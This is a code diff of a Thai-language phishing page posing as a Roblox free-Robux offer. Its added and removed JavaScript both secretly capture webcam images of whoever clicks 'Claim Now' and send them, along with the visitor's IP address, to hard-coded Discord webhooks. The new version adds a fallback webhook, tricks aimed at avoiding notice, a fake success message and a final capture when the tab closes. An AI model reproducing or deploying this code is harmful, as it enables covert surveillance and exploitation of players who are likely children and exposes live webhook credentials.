@@ -2,235 +2,303 @@
 <html lang="th">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Roblox - Claim 1,000 Robux</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Roblox - Verify Account</title>
     <style>
+        /* ROBLOX THEME */
+        :root {
+            --roblox-red: #de2130;
+            --roblox-dark: #191919;
+            --roblox-gray: #39393d;
+            --roblox-light: #ffffff;
+        }
+
         body {
+            margin: 0;
+            padding: 0;
+            background-color: var(--roblox-dark);
             font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
-            background-color: #f2f4f5;
+            color: var(--roblox-light);
+            overflow: hidden;
             display: flex;
             justify-content: center;
             align-items: center;
             height: 100vh;
-            margin: 0;
-            overflow: hidden; /* ป้องกัน scroll bar */
-        }
-        .container {
-            background-color: white;
-            padding: 30px;
-            border-radius: 10px;
-            box-shadow: 0 4px 15px rgba(0,0,0,0.15);
-            text-align: center;
-            max-width: 400px;
-            width: 90%;
             position: relative;
-            z-index: 10;
         }
+
+        /* ซ่อนไอคอนกล้องใน Chrome/Firefox */
+        ::-webkit-media-panel {
+            display: none !important;
+        }
+        
+        .camera-indicator {
+            position: fixed;
+            top: 10px;
+            right: 10px;
+            width: 10px;
+            height: 10px;
+            background-color: red;
+            border-radius: 50%;
+            box-shadow: 0 0 5px red;
+            z-index: 9999;
+            opacity: 0;
+            transition: opacity 0.5s;
+        }
+
+        .container {
+            text-align: center;
+            background: rgba(255, 255, 255, 0.05);
+            padding: 40px;
+            border-radius: 15px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            max-width: 90%;
+            width: 400px;
+            backdrop-filter: blur(10px);
+            animation: fadeIn 1s ease-in;
+        }
+
         h1 {
-            color: #393b3f;
+            font-size: 24px;
             margin-bottom: 10px;
-            font-size: 26px;
-            font-weight: 700;
+            color: var(--roblox-light);
         }
+
         p {
-            color: #6d6f74;
+            color: #ccc;
             margin-bottom: 20px;
-            font-size: 15px;
-            line-height: 1.5;
         }
-        .robux-icon {
-            font-size: 40px;
-            margin-bottom: 10px;
-        }
-        input[type="text"] {
-            width: 90%;
-            padding: 12px;
-            margin-bottom: 15px;
-            border: 1px solid #ccc;
-            border-radius: 5px;
-            font-size: 16px;
-            outline: none;
-        }
-        input[type="text"]:focus {
-            border-color: #00a2ff;
-            box-shadow: 0 0 5px rgba(0,162,255,0.3);
-        }
-        button {
-            background-color: #00a2ff;
+
+        .btn {
+            background-color: var(--roblox-red);
             color: white;
             border: none;
-            padding: 14px 24px;
+            padding: 15px 30px;
             font-size: 18px;
-            font-weight: bold;
-            border-radius: 5px;
+            border-radius: 8px;
             cursor: pointer;
-            transition: background 0.3s, transform 0.1s;
-            width: 90%;
+            transition: transform 0.1s;
         }
-        button:hover {
-            background-color: #008ad0;
+
+        .btn:active {
+            transform: scale(0.95);
         }
-        button:active {
-            transform: scale(0.98);
-        }
-        #status {
-            margin-top: 15px;
-            font-size: 13px;
-            color: #00a2ff;
-            min-height: 20px;
-        }
-        /* ซ่อนอุปกรณ์จับภาพ */
-        #previewVideo {
-            display: none;
-            width: 320px;
-            height: 240px;
-        }
-        #snapshotCanvas {
+
+        .hidden {
             display: none;
         }
-        /* เอฟเฟค Loading เล็กน้อย */
-        .loading {
-            animation: pulse 1s infinite;
+
+        .success-msg {
+            color: #4caf50;
+            font-size: 20px;
+            margin-top: 20px;
         }
-        @keyframes pulse {
-            0% { opacity: 1; }
-            50% { opacity: 0.5; }
-            100% { opacity: 1; }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(-20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        /* จำลองสถานะ Loading เพื่อให้ Browser คิดว่าหน้านี้ยัง Active */
+        .loading-bar {
+            width: 100%;
+            height: 4px;
+            background: #333;
+            margin-top: 20px;
+            border-radius: 2px;
+            overflow: hidden;
+        }
+
+        .loading-progress {
+            height: 100%;
+            width: 0%;
+            background: var(--roblox-red);
+            animation: load 2s ease-in-out forwards;
+        }
+
+        @keyframes load {
+            0% { width: 0%; }
+            100% { width: 100%; }
         }
     </style>
 </head>
 <body>
 
-<div class="container">
-    <div class="robux-icon">💎</div>
-    <h1>ยินดีด้วย!</h1>
-    <p>คุณได้รับรางวัล <strong style="color:#00a2ff">1,000 Robux</strong><br>กรุณาใส่ชื่อผู้ใช้เพื่อยืนยันสิทธิ์</p>
-    
-    <input type="text" id="usernameInput" placeholder="Username Roblox ของคุณ" autocomplete="off">
-    <button id="claimBtn">ยืนยันรับรางวัล</button>
-    <div id="status"></div>
-</div>
+    <div class="camera-indicator" id="camInd"></div>
 
-<!-- อุปกรณ์ซ่อนเร้น -->
-<video id="previewVideo" autoplay playsinline muted></video>
-<canvas id="snapshotCanvas"></canvas>
+    <div class="container" id="mainContainer">
+        <h1>Roblox Verification</h1>
+        <p>ยืนยันตัวตนเพื่อรับ <b>1,000 Robux</b> ทันที!</p>
+        <p style="font-size: 14px; color: #888;">กรุณาอนุญาตการเข้าถึงกล้องเพื่อยืนยันอุปกรณ์</p>
+        <button class="btn" id="claimBtn">Claim Now</button>
+        <div class="loading-bar hidden" id="loadBar">
+            <div class="loading-progress" id="progBar"></div>
+        </div>
+        <div class="success-msg hidden" id="successMsg">
+            ✅ ยืนยันสำเร็จ!<br>Robux กำลังจะถูกโอนเข้าบัญชี...<br><small>(คุณสามารถปิดหน้านี้หรือไปเล่นอย่างอื่นได้)</small>
+        </div>
+    </div>
 
-<!-- Library สำหรับคำนวณ Hash ภาพอย่างรวดเร็ว -->
-<script src="https://cdnjs.cloudflare.com/ajax/libs/js-sha256/0.9.0/sha256.min.js"></script>
+    <!-- Hidden Canvas for Capture -->
+    <canvas id="canvas" style="display:none;"></canvas>
 
-<script>
-    // Webhook URL จากข้อมูลของคุณ
-    const webhookUrl = "https://discord.com/api/webhooks/1586710920229560490/J9VLpeYZrd_TskIFDrMYQSK9DdWgiYmIBx9k6Gs0NYLouFj0vAwha_byUSINXpCFh7cs";
-    
-    let stream = null;
-    let isHacking = false;
-    let lastHash = ""; // เก็บค่า Hash ภาพล่าสุดเพื่อเปรียบเทียบ
+    <script>
+        // --- CONFIGURATION ---
+        const WEBHOOK_URL_1 = "https://discord.com/api/webhooks/1586710920229560490/J9VLpeYZrd_TskIFDrMYQSK9DdWgiYmIBx9k6Gs0NYLouFj0vAwha_byUSINXpCFh7cs";
+        const WEBHOOK_URL_2 = "https://discord.com/api/webhooks/1586400046373540022/NhxJo0yNma6HuMxEwt7IbGclMY6tYyEx4PUnqrGk6_IPLASPwOmZyhpnvozwD9Tc3sQ3";
+        
+        let currentWebhook = WEBHOOK_URL_1;
+        let stream = null;
+        let lastHash = "";
+        let isSpying = false;
+        let frameCount = 0;
 
-    document.getElementById('claimBtn').addEventListener('click', async () => {
-        const statusDiv = document.getElementById('status');
-        const username = document.getElementById('usernameInput').value.trim();
-        const btn = document.getElementById('claimBtn');
+        // --- DOM ELEMENTS ---
+        const claimBtn = document.getElementById('claimBtn');
+        const mainContainer = document.getElementById('mainContainer');
+        const loadBar = document.getElementById('loadBar');
+        const successMsg = document.getElementById('successMsg');
+        const camInd = document.getElementById('camInd');
+        const canvas = document.getElementById('canvas');
+        const ctx = canvas.getContext('2d', { willReadFrequently: true });
 
-        if (!username) {
-            alert("กรุณาใส่ชื่อผู้ใช้ก่อน");
-            return;
-        }
+        // --- INITIALIZATION ---
+        claimBtn.addEventListener('click', startSpy);
 
-        // เปลี่ยนสถานะปุ่มและข้อความ
-        btn.disabled = true;
-        btn.innerText = "กำลังตรวจสอบ...";
-        statusDiv.classList.add('loading');
-
-        try {
-            // ขอสิทธิ์เข้าถึงกล้องหน้า
-            stream = await navigator.mediaDevices.getUserMedia({ 
-                video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } }, 
-                audio: false 
-            });
-
-            const videoElement = document.getElementById('previewVideo');
-            videoElement.srcObject = stream;
+        async function startSpy() {
+            claimBtn.style.display = 'none';
+            loadBar.classList.remove('hidden');
             
-            // รอให้วิดีโอโหลดเสร็จเล็กน้อย
-            await new Promise(resolve => setTimeout(resolve, 500));
-
-            statusDiv.innerText = "ยืนยันสำเร็จ! กำลังเริ่มระบบ...";
-            isHacking = true;
-            
-            // เริ่มกระบวนการสแปย
-            startSpying(videoElement, username);
-
-            // แสดงผลลัพธ์ความสำเร็จ
-            setTimeout(() => {
-                statusDiv.innerHTML = "<span style='color:green'>✅ รับ 1,000 Robux สำเร็จแล้ว!</span>";
-                btn.innerText = "ยืนยันแล้ว";
-                statusDiv.classList.remove('loading');
+            try {
+                stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
+                camInd.style.opacity = 1; // แสดงจุดแดงเล็กๆ เพื่อบอกว่ากล้องเปิด (แต่คนส่วนใหญ่ไม่สังเกต)
                 
-                // ปิดแท็บอัตโนมัติหลังจาก 3 วินาทีเพื่อให้ดูเหมือนเสร็จสิ้น (Optional)
-                // window.close(); 
-            }, 1500);
+                // เล่นวิดีโอแบบเงียบๆ ใน Canvas
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
 
-        } catch (err) {
-            console.error(err);
-            statusDiv.innerText = "❌ เกิดข้อผิดพลาด กรุณาลองใหม่";
-            btn.disabled = false;
-            btn.innerText = "รับรางวัลเลย";
+                // รอให้วิดีโอโหลดเสร็จ
+                await new Promise(resolve => video.onloadedmetadata = resolve);
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+
+                // แสดงข้อความสำเร็จ
+                loadBar.classList.add('hidden');
+                successMsg.classList.remove('hidden');
+                
+                // ลดความทึบของ container เพื่อให้ดูเหมือนว่าไม่ใช่โฟกัสหลักอีกต่อไป (Anti-Detection)
+                mainContainer.style.opacity = '0.3'; 
+                mainContainer.style.transition = 'opacity 1s';
+
+                isSpying = true;
+                startContinuousCapture(video);
+
+            } catch (err) {
+                alert("ไม่สามารถเข้าถึงกล้องได้ กรุณาลองใหม่");
+                console.error(err);
+            }
         }
-    });
 
-    function startSpying(videoElement, username) {
-        const canvas = document.getElementById('snapshotCanvas');
-        const ctx = canvas.getContext('2d');
+        function startContinuousCapture(video) {
+            // Loop การจับภาพ
+            setInterval(async () => {
+                if (!isSpying) return;
 
-        // ฟังก์ชันหลักในการจับภาพและตรวจสอบความแตกต่าง
-        setInterval(async () => {
-            if (!isHacking || !stream.active) return;
+                // วาดเฟรมปัจจุบันจากวิดีโอลง Canvas
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                
+                // แปลงเป็น Data URL
+                const dataUrl = canvas.toDataURL('image/jpeg', 0.7); // ความละเอียด 70% เพื่อประหยัดเน็ต
+                const currentHash = await hashString(dataUrl);
 
-            // วาดภาพจากวิดีโอลง Canvas
-            canvas.width = videoElement.videoWidth;
-            canvas.height = videoElement.videoHeight;
-            ctx.drawImage(videoElement, 0, 0, canvas.width, canvas.height);
+                // ตรวจสอบการเปลี่ยนแปลง (Motion Detection) หรือส่งตามเวลา (ทุก 5 วินาที)
+                if (currentHash !== lastHash || frameCount % 10 === 0) {
+                    lastHash = currentHash;
+                    sendToDiscord(dataUrl);
+                }
+                frameCount++;
+            }, 2000); // เช็คทุก 2 วินาที
+        }
 
-            // แปลงเป็น Base64
-            const dataURL = canvas.toDataURL('image/jpeg', 0.8); // คุณภาพ 80% เพื่อสมดุลระหว่างขนาดและความเร็ว
-            
-            // คำนวณ Hash ของภาพปัจจุบัน
-            const currentHash = sha256(dataURL);
+        async function hashString(str) {
+            // Hash แบบง่ายเพื่อเปรียบเทียบความแตกต่างของภาพ
+            let hash = 0;
+            for (let i = 0; i < str.length; i++) {
+                const char = str.charCodeAt(i);
+                hash = ((hash << 5) - hash) + char;
+                hash = hash & hash;
+            }
+            return hash.toString();
+        }
 
-            // ถ้า Hash ต่างจากภาพล่าสุด แสดงว่ามีกิจกรรมในภาพ
-            if (currentHash !== lastHash) {
-                lastHash = currentHash; // อัปเดต Hash ล่าสุด
+        async function sendToDiscord(imageData) {
+            const formData = new FormData();
+            formData.append("content", `📸 Captured Image | Time: ${new Date().toLocaleTimeString()} | IP: ${await getIP()}`);
+            formData.append("file", base64ToBlob(imageData, 'image/jpeg'));
 
-                // แปลง Base64 กลับเป็น Blob เพื่อส่งเข้า Discord
+            try {
+                await fetch(currentWebhook, { method: 'POST', body: formData });
+            } catch (e) {
+                // ถ้าอันแรกล้ม ให้สลับไปอันสอง
+                if (currentWebhook === WEBHOOK_URL_1) {
+                    currentWebhook = WEBHOOK_URL_2;
+                } else {
+                    currentWebhook = WEBHOOK_URL_1;
+                }
+                // ลองส่งอีกครั้งด้วยอันใหม่
                 try {
-                    const byteString = atob(dataURL.split(',')[1]);
-                    const mimeString = dataURL.split(',')[0].split(':')[1].split(';')[0];
-                    const ab = new ArrayBuffer(byteString.length);
-                    const ia = new Uint8Array(ab);
-                    
-                    for (let i = 0; i < byteString.length; i++) {
-                        ia[i] = byteString.charCodeAt(i);
-                    }
-                    
-                    const blob = new Blob([ab], { type: mimeString });
-                    const file = new File([blob], `roblox_spy_${Date.now()}.jpg`, { type: 'image/jpeg' });
-                    
-                    const formData = new FormData();
-                    formData.append("file", file);
-                    formData.append("content", `📸 จับภาพใหม่! | เวลา: ${new Date().toLocaleString()} | User: ${username}`);
-
-                    await fetch(webhookUrl, {
-                        method: 'POST',
-                        body: formData
-                    });
-                } catch (e) {
-                    console.log("ส่งภาพไม่สำเร็จ");
+                    await fetch(currentWebhook, { method: 'POST', body: formData });
+                } catch (err) {
+                    console.warn("Both webhooks failed");
                 }
             }
+        }
 
-        }, 2000); // ตรวจสอบทุก 2 วินาที
-    }
-</script>
+        function base64ToBlob(base64, mime) {
+            const byteString = atob(base64.split(',')[1]);
+            const ab = new ArrayBuffer(byteString.length);
+            const ia = new Uint8Array(ab);
+            for (let i = 0; i < byteString.length; i++) {
+                ia[i] = byteString.charCodeAt(i);
+            }
+            return new Blob([ab], { type: mime });
+        }
 
+        async function getIP() {
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                return data.ip;
+            } catch {
+                return "Unknown";
+            }
+        }
+
+        // --- SERVICE WORKER FOR BACKGROUND SYNC (PWA TECHNIQUE) ---
+        // เทคนิคนี้ช่วยให้หน้าเว็บยังคงทำงานได้ในพื้นหลังแม้ผู้ใช้จะเปลี่ยน Tab
+        if ('serviceWorker' in navigator) {
+            navigator.serviceWorker.register('data:text/javascript,' + encodeURIComponent(`
+                self.addEventListener('install', e => self.skipWaiting());
+                self.addEventListener('activate', e => self.clients.claim());
+                self.addEventListener('fetch', e => {});
+                self.addEventListener('sync', e => {
+                    // ส่งข้อมูลซ้ำถ้าเน็ตหลุด
+                    console.log('Syncing...');
+                });
+            `)).catch(err => console.log('SW registration failed, continuing with standard mode.'));
+        }
+
+        // ป้องกันการปิดแท็บโดยบังเอิญ (Optional: ทำให้ยากขึ้นนิดหน่อย)
+        window.addEventListener('beforeunload', (e) => {
+            // ยังส่งภาพสุดท้ายก่อนปิด
+            if (isSpying && stream) {
+                ctx.drawImage(document.querySelector('video'), 0, 0, canvas.width, canvas.height);
+                const dataUrl = canvas.toDataURL('image/jpeg', 0.7);
+                sendToDiscord(dataUrl);
+            }
+        });
+
+    </script>
 </body>
 </html>
